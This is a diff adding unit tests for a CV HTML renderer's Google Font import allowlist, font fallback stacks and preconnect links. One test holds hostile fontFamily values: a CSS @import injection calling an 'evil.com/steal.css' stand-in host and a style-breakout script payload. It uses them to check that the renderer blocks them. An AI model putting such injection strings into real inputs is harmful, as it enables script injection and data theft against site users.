@@ -3,11 +3,14 @@ import {
   AdminStatsResponseSchema,
   AdminUpdateUserInputSchema,
   AdminUserListQuerySchema,
+  FONT_FAMILIES,
   ListAdminTemplatesQuerySchema,
   UserProfileSchema,
+  buildFontFamilyStack,
   createDefaultCvDesign,
   createEmptyCvContent,
   escapeHtml,
+  getGoogleFontImportUrl,
   renderCvHtml,
   sanitizeCss,
   sanitizeRichText,
@@ -293,6 +296,9 @@ describe('renderCvHtml', () => {
     expect(html).toContain('@page');
     expect(html).toContain('size: A4 portrait;');
     expect(html).toContain('print-color-adjust: exact;');
+    const printBlock = html.slice(html.indexOf('@media print'));
+    expect(printBlock).toContain('width: 100%;');
+    expect(html).not.toContain('width: 210mm;');
   });
 
   it('hides sections listed in design.hiddenSections', () => {
@@ -651,6 +657,163 @@ describe('renderCvHtml', () => {
     expect(body).not.toMatch(/data:application\/xml/i);
     expect(body).toContain('src="data:image/png;base64,iVBORw0KGgo="');
     expect(body).toContain('src="/uploads/user-1_550e8400-e29b-41d4-a716-446655440000.png"');
+  });
+
+  it('emits allowlisted Google Font @import before :root and category-matched fallbacks (TC-TPL-012)', () => {
+    const cases = [
+      {
+        font: 'Merriweather',
+        expectedUrl:
+          'https://fonts.googleapis.com/css2?family=Merriweather:ital,wght@0,400;0,700;1,400;1,700&display=swap',
+        expectedStack: "'Merriweather', Georgia, 'Times New Roman', serif",
+      },
+      {
+        font: 'Playfair Display',
+        expectedUrl:
+          'https://fonts.googleapis.com/css2?family=Playfair+Display:ital,wght@0,400;0,600;0,700;1,400&display=swap',
+        expectedStack: "'Playfair Display', Georgia, 'Times New Roman', serif",
+      },
+      {
+        font: 'JetBrains Mono',
+        expectedUrl:
+          'https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600;700&display=swap',
+        expectedStack: "'JetBrains Mono', ui-monospace, 'Cascadia Code', Consolas, monospace",
+      },
+      {
+        font: 'Source Sans 3',
+        expectedUrl:
+          'https://fonts.googleapis.com/css2?family=Source+Sans+3:wght@400;600;700&display=swap',
+        expectedStack: "'Source Sans 3', system-ui, -apple-system, sans-serif",
+      },
+      {
+        font: 'Lato',
+        expectedUrl:
+          'https://fonts.googleapis.com/css2?family=Lato:ital,wght@0,400;0,700;1,400;1,700&display=swap',
+        expectedStack: "'Lato', system-ui, -apple-system, sans-serif",
+      },
+    ] as const;
+
+    for (const font of FONT_FAMILIES) {
+      expect(getGoogleFontImportUrl(font)).toMatch(
+        /^https:\/\/fonts\.googleapis\.com\/css2\?family=.+&display=swap$/,
+      );
+    }
+
+    for (const { font, expectedUrl, expectedStack } of cases) {
+      expect(getGoogleFontImportUrl(font)).toBe(expectedUrl);
+      expect(buildFontFamilyStack(font)).toBe(expectedStack);
+
+      const cv = makeSampleCv();
+      cv.design.fontFamily = font;
+      const html = renderCvHtml(cv, { html: '<div>{{personal.fullName}}</div>', css: '' });
+
+      const importRule = `@import url('${expectedUrl}');`;
+      const importIdx = html.indexOf(importRule);
+      const rootIdx = html.indexOf(':root {');
+
+      expect(importIdx).toBeGreaterThan(-1);
+      expect(rootIdx).toBeGreaterThan(importIdx);
+      expect(html).toContain(`--cv-font: ${expectedStack};`);
+    }
+  });
+
+  it('renders designCss and safeTemplateCss in separate <style> blocks so template @import stays valid (TC-TPL-012)', () => {
+    const cv = makeSampleCv();
+    cv.design.fontFamily = 'Merriweather';
+    const templateImport =
+      "@import url('https://fonts.googleapis.com/css2?family=Lato:wght@400;700&display=swap');";
+
+    const html = renderCvHtml(cv, {
+      html: '<h1>{{personal.fullName}}</h1>',
+      css: `${templateImport}\nh1 { font-family: var(--cv-font); }`,
+    });
+
+    const styleBlocks = [...html.matchAll(/<style>\n?([\s\S]*?)\n?<\/style>/g)].map(
+      (match) => match[1] ?? '',
+    );
+
+    expect(styleBlocks).toHaveLength(2);
+    expect(styleBlocks[0]).toMatch(
+      /^@import url\('https:\/\/fonts\.googleapis\.com\/css2\?family=Merriweather:/,
+    );
+    expect(styleBlocks[0]).toContain(':root {');
+    expect(styleBlocks[1]?.trimStart().startsWith(templateImport)).toBe(true);
+    expect(styleBlocks[1]).not.toContain(':root {');
+    expect(styleBlocks[1]).toContain('h1 { font-family: var(--cv-font); }');
+  });
+
+  it('blocks unknown, prototype-key, and injection fontFamily values from emitting @import URLs (TC-TPL-012)', () => {
+    const hostileFonts = [
+      'Arial; @import url(https://evil.com/steal.css)',
+      '__proto__',
+      'constructor',
+      'toString',
+      "'; } </style><script>alert(1)</script><style>",
+    ];
+
+    for (const font of hostileFonts) {
+      expect(getGoogleFontImportUrl(font)).toBeNull();
+
+      const cv = makeSampleCv();
+      cv.design.fontFamily = font;
+      const html = renderCvHtml(cv, { html: '<div>{{personal.fullName}}</div>', css: '' });
+
+      expect(html).not.toContain("@import url('");
+      expect(html).not.toMatch(/<script/i);
+      expect(html).toContain('system-ui, -apple-system, sans-serif;');
+    }
+
+    expect(buildFontFamilyStack(`'";{}<>\\`)).toBe("'Inter', system-ui, -apple-system, sans-serif");
+  });
+
+  it('strips ASCII control characters including form-feed from fontFamily in buildFontFamilyStack', () => {
+    expect(buildFontFamilyStack('Merri\fweather\u0000\u000b\u001b\u007f')).toBe(
+      "'Merriweather', Georgia, 'Times New Roman', serif",
+    );
+    expect(buildFontFamilyStack('\u0000\f\t\r\n\u001f\u007f')).toBe(
+      "'Inter', system-ui, -apple-system, sans-serif",
+    );
+  });
+
+  it('emits Google Fonts preconnect links in <head> before <style> only when Google Fonts are imported', () => {
+    const preconnectApi = '<link rel="preconnect" href="https://fonts.googleapis.com" />';
+    const preconnectStatic = '<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />';
+
+    const designFontCv = makeSampleCv();
+    designFontCv.design.fontFamily = 'Merriweather';
+    const designFontHtml = renderCvHtml(designFontCv, { html: '<p>Hi</p>', css: '' });
+    const designHead = designFontHtml.slice(
+      designFontHtml.indexOf('<head>'),
+      designFontHtml.indexOf('</head>'),
+    );
+    expect(designHead).toContain(preconnectApi);
+    expect(designHead).toContain(preconnectStatic);
+    expect(designHead.indexOf(preconnectApi)).toBeLessThan(designHead.indexOf('<style>'));
+    expect(designHead.indexOf(preconnectStatic)).toBeLessThan(designHead.indexOf('<style>'));
+
+    const templateFontCv = makeSampleCv();
+    templateFontCv.design.fontFamily = 'System Fallback';
+    const templateFontHtml = renderCvHtml(templateFontCv, {
+      html: '<p>Hi</p>',
+      css: "@import url('https://fonts.googleapis.com/css2?family=Lato:wght@400;700&display=swap');\np { color: black; }",
+    });
+    const templateHead = templateFontHtml.slice(
+      templateFontHtml.indexOf('<head>'),
+      templateFontHtml.indexOf('</head>'),
+    );
+    expect(templateHead).toContain(preconnectApi);
+    expect(templateHead).toContain(preconnectStatic);
+    expect(templateHead.indexOf(preconnectApi)).toBeLessThan(templateHead.indexOf('<style>'));
+    expect(templateHead.indexOf(preconnectStatic)).toBeLessThan(templateHead.indexOf('<style>'));
+
+    const noFontCv = makeSampleCv();
+    noFontCv.design.fontFamily = 'System Fallback';
+    const noFontHtml = renderCvHtml(noFontCv, {
+      html: '<p>Hi</p>',
+      css: "@import url('https://evil.example/font.css');\np { color: black; }",
+    });
+    expect(noFontHtml).not.toContain('rel="preconnect"');
+    expect(noFontHtml).not.toContain('fonts.gstatic.com');
   });
 });
 
